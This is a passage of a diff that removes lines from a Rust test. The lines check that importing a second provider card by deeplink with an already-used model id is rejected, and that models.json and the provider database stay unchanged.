-    );
-
-    // 同一个模型 id 已被占用：另一张卡拒绝导入，不改 models.json、不留脏卡片
-    let other_card = provider_link("workbuddy", None).replace("name=Example", "name=Other");
-    let err =
-        super::import_provider_from_deeplink(&state, parse_deeplink_url(&other_card).unwrap())
-            .expect_err("model id already taken");
-    assert!(err.to_string().contains("example-model"), "{err}");
-    assert_eq!(read_models(), written);
-    assert_eq!(
-        state
-            .db
-            .get_all_providers(&AppType::WorkBuddy)
-            .unwrap()
-            .len(),
-        1
-    );
 }
 
 #[test]
